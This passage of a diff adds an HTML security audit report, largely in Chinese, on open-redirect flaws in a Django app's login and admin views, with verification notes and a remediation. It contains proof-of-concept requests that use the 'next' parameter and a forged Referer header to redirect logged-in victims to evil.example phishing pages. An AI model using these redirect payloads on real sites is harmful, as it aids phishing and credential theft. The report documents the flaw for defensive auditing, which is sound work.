+GET /account/login/?next=https://evil.example/fake-login   -> 200，next 被存入 request.session['login_redirect_url']
+POST /account/login/ username=victim&password=...        -> 302 Location: https://evil.example/fake-login
+```
+
+3) admin 后台跳转目标来自 Referer 头，可以用 curl 直接伪造：
+```
+GET /admin/login/ HTTP/1.1
+Referer: https://evil.example/phish
+-> request.session['previous_url'] = 'https://evil.example/phish'；登录成功后 302 到该地址
+```
+（本环境 http_probe 仅允许只读 GET，未实际触发 logout 跳转以防破坏会话状态；跳转逻辑由代码直接确认。）</pre></div>
+          <div class="detail"><strong>Verification:</strong> [代码审查（read_file: account/views.py:23-60、admin/views.py:48-70；确认全库无 is_safe_url 引用）+ http_probe 只读确认 /account/login/ 入口可达] read_file 确认三处跳转目标均直接取自请求参数/请求头，无任何白名单或 is_safe_url 校验。http_probe：GET /account/login/ -> 200（入口存在）。未实际触发 logout 与登录后跳转（属状态变更请求，工具仅允许只读 GET）。</div>
+          
+          <div class="detail remediation"><strong>Remediation:</strong> 使用 django.utils.http.is_safe_url(url, host=request.get_host()) 校验 next / Referer，仅允许同源且为相对路径（或以 '/' 开头且不以 '//' 开头）；admin 登录后跳转不应用 HTTP_REFERER，应固定到 /admin/；或采用白名单。</div>
+        </div>
+  </div>
+</div>
+
+<script>
+function filterCards(filter) {
+  document.querySelectorAll('.filter-btn').forEach(b => b.classList.remove('active'));
+  event.target.classList.add('active');
+  document.querySelectorAll('.card').forEach(card => {
+    if (filter === 'all') { card.classList.remove('hidden'); return; }
+    const sev = card.dataset.severity;
+    const status = card.dataset.status;
+    if (filter === 'verified') { card.classList.toggle('hidden', status !== 'verified'); }
+    else if (filter === 'not_executed') { card.classList.toggle('hidden', status !== 'not_executed' && status !== 'unknown'); }
+    else { card.classList.toggle('hidden', sev !== filter); }
+  });
+}
+</script>
+</body>
+</html>
